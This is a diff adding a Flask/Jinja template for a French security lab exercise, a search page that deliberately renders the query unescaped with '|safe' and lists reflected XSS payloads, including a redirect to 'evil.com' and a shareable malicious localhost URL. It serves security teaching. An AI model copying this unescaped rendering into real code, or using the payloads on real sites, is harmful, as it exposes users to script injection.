@@ -1,0 +1,81 @@
+{% extends "base.html" %}
+
+{% block title %}Recherche - TP Sécurité{% endblock %}
+
+{% block content %}
+<div class="row">
+    <div class="col-md-8">
+        <h2>🔍 Recherche d'Articles</h2>
+        
+        <form action="{{ url_for('search') }}" method="GET" class="mb-4">
+            <div class="input-group">
+                <input type="text" class="form-control" name="q" value="{{ query }}" placeholder="Rechercher dans les articles...">
+                <button class="btn btn-primary" type="submit">Rechercher</button>
+            </div>
+        </form>
+        
+        {% if query %}
+        <div class="vulnerability-warning">
+            <h5>⚠️ Vulnérabilité XSS dans l'affichage</h5>
+            <p>Le terme recherché est affiché sans échappement dans les résultats ci-dessous.</p>
+        </div>
+        
+        <h3>Résultats pour : "{{ query|safe }}"</h3>
+        
+        {% if results %}
+            {% for article in results %}
+            <div class="card mb-3">
+                <div class="card-body">
+                    <h5 class="card-title">{{ article[1] }}</h5>
+                    <p class="card-text">{{ article[2][:150] }}...</p>
+                    <p class="card-text"><small class="text-muted">Par {{ article[3] }}</small></p>
+                    <a href="{{ url_for('article_detail', article_id=article[0]) }}" class="btn btn-sm btn-primary">Lire l'article</a>
+                </div>
+            </div>
+            {% endfor %}
+        {% else %}
+            <div class="alert alert-info">
+                Aucun résultat trouvé pour "{{ query|safe }}".
+            </div>
+        {% endif %}
+        {% endif %}
+    </div>
+    
+    <div class="col-md-4">
+        <div class="attack-demo">
+            <h5>🎯 Exemples d'Attaques XSS via Recherche</h5>
+            <p>Testez ces termes de recherche :</p>
+            
+            <h6>Script simple :</h6>
+            <code>&lt;script&gt;alert('XSS dans la recherche!')&lt;/script&gt;</code><br><br>
+            
+            <h6>Image malveillante :</h6>
+            <code>&lt;img src=x onerror=alert('Recherche XSS')&gt;</code><br><br>
+            
+            <h6>Injection avec événement :</h6>
+            <code>"&gt;&lt;svg onload=alert('XSS')&gt;</code><br><br>
+            
+            <h6>Test avec redirection :</h6>
+            <code>&lt;script&gt;location.href='//evil.com'&lt;/script&gt;</code>
+        </div>
+        
+        <div class="vulnerability-warning mt-3">
+            <h5>📊 Analyse de la Vulnérabilité</h5>
+            <p>Cette page est vulnérable car :</p>
+            <ul>
+                <li>Le paramètre <code>query</code> est affiché sans échappement</li>
+                <li>L'utilisateur peut contrôler ce qui s'affiche</li>
+                <li>Aucune validation côté serveur</li>
+                <li>Aucune protection CSP</li>
+            </ul>
+        </div>
+        
+        <div class="attack-demo mt-3">
+            <h5>🔗 Partage d'URL Malveillante</h5>
+            <p>Vous pouvez créer des liens malveillants comme :</p>
+            <code>http://localhost:5000/search?q=&lt;script&gt;alert('XSS')&lt;/script&gt;</code>
+            <p class="mt-2"><em>Partagez ce lien avec d'autres utilisateurs pour voir l'effet !</em></p>
+        </div>
+    </div>
+</div>
+{% endblock %}
